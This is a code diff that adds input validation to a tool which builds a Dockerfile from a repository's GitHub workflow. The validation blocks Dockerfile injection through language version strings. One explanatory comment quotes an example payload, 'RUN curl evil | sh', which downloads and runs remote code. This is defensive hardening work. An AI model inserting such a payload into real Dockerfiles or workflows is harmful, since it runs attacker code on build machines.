@@ -7,10 +7,25 @@ setup-* actions actually provision.
 """
 from __future__ import annotations
 
+import re
 from dataclasses import dataclass
 
 from .resolve_actions import PinnedAction
 from .workflow import Job
+
+# language versions come straight from the target repo's workflow YAML
+# (with: python-version: ...) and get string-templated into the generated
+# Dockerfile below -- unlike the other generated files (workflow-snapshot.yml,
+# environment.json, docker-compose.yml), which go through yaml.safe_dump/
+# json.dumps and can't be broken this way, a Dockerfile has no equivalent
+# safe serializer. A version containing a newline is a Dockerfile-injection
+# payload (`RUN curl evil | sh`), so this is validated before use, not
+# assumed safe just because it round-tripped through a YAML parser.
+_SAFE_VERSION_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9./+_-]{0,63}$")
+
+
+class UnsafeVersionError(ValueError):
+    pass
 
 # GitHub's `ubuntu-latest` label has moved Ubuntu versions over time; this is
 # necessarily a snapshot, not a live lookup, because GitHub doesn't publish a
@@ -146,6 +161,14 @@ def generate_dockerfile(runs_on: str, languages: list[DetectedLanguage]) -> str:
     stages = []
     copies = []
     for lang in languages:
+        if not _SAFE_VERSION_RE.fullmatch(lang.version):
+            raise UnsafeVersionError(
+                f"refusing to put {lang.name} version {lang.version!r} into the Dockerfile: "
+                "it doesn't look like a version string (contains a newline, quote, or other "
+                "character outside [A-Za-z0-9./+_-]). This is either a very unusual workflow "
+                "or a Dockerfile-injection attempt via the with: input -- either way, not "
+                "safe to template in as-is."
+            )
         spec = _LANGUAGES[lang.name]
         image = spec.base_image.format(version=lang.version)
         stages.append(f"FROM {image} AS lang_{lang.name}")
